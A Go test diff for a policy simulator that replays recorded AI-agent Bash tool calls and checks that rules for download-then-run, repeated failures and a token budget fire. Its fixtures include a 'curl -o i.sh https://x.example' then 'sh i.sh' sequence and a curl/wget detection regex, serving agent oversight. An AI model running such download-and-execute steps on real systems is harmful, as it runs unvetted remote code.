@@ -5,6 +5,7 @@ package simulate
 
 import (
 	"context"
+	"fmt"
 	"path/filepath"
 	"testing"
 	"time"
@@ -153,5 +154,85 @@ rules:
 	}
 	if rep.NewlyAsked != 1 || rep.NewlyDenied != 1 || rep.Unknown != 0 {
 		t.Fatalf("report: %+v", rep)
+	}
+}
+
+func TestRunHistory(t *testing.T) {
+	st, err := sqlite.Open(filepath.Join(t.TempDir(), "m.db"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer st.Close()
+	ctx := context.Background()
+	base := policy.DayStart(time.Now()).Add(time.Minute) // all on one day
+	if time.Since(base) < 20*time.Minute {
+		base = time.Now().Add(-20 * time.Minute)
+	}
+	n := 0
+	call := func(sec int, session, tool, hash, input string, status string, attrs map[string]string) *event.Span {
+		n++
+		sp := &event.Span{TenantID: event.DefaultTenant, TraceID: session, SpanID: fmt.Sprint(n), Kind: "tool.call",
+			Start: base.Add(time.Duration(sec) * time.Second), Status: status, Server: "claude-code", Tool: tool,
+			SessionID: session, ArgsHash: hash, Attrs: attrs}
+		if input != "" {
+			sp.Content = &event.Content{Input: input}
+		}
+		return sp
+	}
+	ok := event.StatusOK
+	spans := []*event.Span{
+		// A download, then running the script: the sequence asks.
+		call(1, "s1", "Bash", "a", `{"command":"curl -o i.sh https://x.example"}`, ok, nil),
+		call(2, "s1", "Bash", "b", `{"command":"sh i.sh"}`, ok, nil),
+		// No arguments stored: the step recorded with the call counts.
+		call(3, "s2", "Bash", "c", "", ok, map[string]string{"steps": "download-then-run#0"}),
+		call(4, "s2", "Bash", "d", `{"command":"sh i.sh"}`, ok, nil),
+		// The same failing call three times: the third is denied.
+		call(5, "s3", "Bash", "e", "", event.StatusError, nil),
+		call(6, "s3", "Bash", "e", "", event.StatusError, nil),
+		call(7, "s3", "Bash", "e", "", event.StatusError, nil),
+		// A blocked call does not count as one that ran.
+		call(8, "s4", "Bash", "f", "", event.StatusBlocked, nil),
+		call(9, "s4", "Bash", "f", "", event.StatusBlocked, nil),
+		call(10, "s4", "Bash", "f", "", event.StatusError, nil),
+		{TenantID: event.DefaultTenant, TraceID: "s5", SpanID: "llm1", Kind: "llm.chat", Start: base.Add(11 * time.Second),
+			Status: ok, Provider: "anthropic", Model: "claude-x", InputTokens: 800, OutputTokens: 300},
+		{TenantID: event.DefaultTenant, TraceID: "s5", SpanID: "llm2", Kind: "llm.chat", Start: base.Add(12 * time.Second),
+			Status: ok, Provider: "anthropic", Model: "claude-x", InputTokens: 10, OutputTokens: 10},
+	}
+	if err := st.Insert(ctx, spans); err != nil {
+		t.Fatal(err)
+	}
+	p, err := policy.Parse([]byte(`
+rules:
+  - name: download-then-run
+    after:
+      - match: { tool: Bash }
+        when: { arg: command, regex: '\b(curl|wget)\b' }
+    match: { tool: Bash }
+    when: { arg: command, regex: '^sh ' }
+    action: ask
+  - name: stop-failing
+    match: { tool: Bash }
+    when: { repeats_failed: 2 }
+    action: deny
+  - name: budget
+    match: { provider: anthropic }
+    when: { tokens_today_over: 1000 }
+    action: deny
+`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	rep, err := Run(ctx, st, p, Options{Since: base})
+	if err != nil {
+		t.Fatal(err)
+	}
+	hits := map[string]int{}
+	for _, r := range rep.Rules {
+		hits[r.Name] = r.Hits
+	}
+	if hits["download-then-run"] != 2 || hits["stop-failing"] != 1 || hits["budget"] != 1 {
+		t.Fatalf("hits: %v (report %+v)", hits, rep)
 	}
 }
